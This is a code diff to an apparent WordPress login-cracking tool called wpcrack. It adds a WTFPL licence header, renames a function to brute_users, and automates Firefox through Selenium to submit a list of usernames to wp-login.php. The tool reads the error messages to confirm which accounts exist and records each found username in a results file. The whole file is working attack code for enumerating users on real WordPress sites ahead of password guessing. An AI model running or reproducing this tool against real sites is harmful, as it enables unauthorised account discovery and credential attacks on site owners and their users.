@@ -1,3 +1,19 @@
+"""
+            DO WHAT THE FUCK YOU WANT TO PUBLIC LICENSE
+                    Version 2, December 2004
+
+ Copyright (C) 2026 Rickert155 <maksim@webcadev.ru>
+
+ Everyone is permitted to copy and distribute verbatim or modified
+ copies of this license document, and changing it is allowed as long
+ as the name is changed.
+
+            DO WHAT THE FUCK YOU WANT TO PUBLIC LICENSE
+   TERMS AND CONDITIONS FOR COPYING, DISTRIBUTION AND MODIFICATION
+
+  0. You just DO WHAT THE FUCK YOU WANT TO.
+"""
+
 import sys
 import time
 from wpcrack.core.colors import *
@@ -7,7 +23,8 @@ from wpcrack.core.core import (
         get_wordlist, 
         divide_line,
         get_mode,
-        log_info
+        log_info,
+        recording_user
         )
 from wpcrack.core.driver_firefox import driver_firefox
 from wpcrack.triggers import (
@@ -17,7 +34,7 @@ from wpcrack.triggers import (
         )
 from selenium.webdriver.common.by import By
 
-def check_users(data:dict[str]):
+def brute_users(data:dict[str]):
     users_file = data["--users"]
     url = data["--url"]
     url = update_url(url=url)
@@ -48,25 +65,25 @@ def check_users(data:dict[str]):
             f"| {BOLD}url:              {GREEN}{url}{RESET}\n"
             f"| {BOLD}wordlist:         {GREEN}{users_file}{RESET}\n"
             f"| {BOLD}users:            {GREEN}{len(users_list)}{RESET}\n"
-            f"| {BOLD}login field:      {GREEN}name={login_field}{RESET}\n"
-            f"| {BOLD}password field:   {GREEN}name={password_field}{RESET}\n"
-            f"| {BOLD}login error:      {GREEN}id={login_error}{RESET}\n"
-            f"| {BOLD}submit:           {GREEN}name={submit_button}{RESET}\n"
             f"| {BOLD}headless mode:    {GREEN}{headless_mode}{RESET}\n"
             f"|{divide_line()[:-1]}"
             )
-
+    
     if "wp_lang=en_US" not in url:
         url = f"{url}?wp_lang=en_US"
+    result_file_name = url.split("://")[1].split("/wp-login.php")[0]
+    result_file_name = result_file_name.replace("/", "-")
+    result_file_name = f"{result_file_name}-brute-users.txt"
     try:
         driver = driver_firefox()
+        driver.get(url)
+        time.sleep(3)
         
         for count_user, user in enumerate(users_list, start=1):
             print(
                     f"| [{RED}{count_user}{RESET}/{GREEN}{len(users_list)}{RESET}] "
                     f"{GREEN}check username: {user}{RESET}"
                     )
-            driver.get(url)
             
             login_input = driver.find_element(By.NAME, login_field)
             password_input = driver.find_element(By.NAME, password_field)
@@ -76,7 +93,15 @@ def check_users(data:dict[str]):
             password_input.send_keys(default_password)
             submit_input.click()
 
-            error = driver.find_element(By.ID, login_error).text
+            try:
+                error = driver.find_element(By.ID, login_error).text
+            except Exception as err:
+                page_source = driver.page_source
+                if user not in page_source:
+                    sys.exit(f"{RED}unknown error...{RESET}")
+                else:
+                    recording_user(file_name=result_file_name, user=user)
+                    continue
             log_info(info=f"user: {user}, error: {error}")
 
             trigger = trigger_user_unknown.replace("[USER]", user)
@@ -100,6 +125,7 @@ def check_users(data:dict[str]):
                 print(
                         f"| {GREEN}USER FOUND: {BOLD}{user}{RESET}"
                         )
+                recording_user(file_name=result_file_name, user=user)
     
         if driver:
             driver.quit()
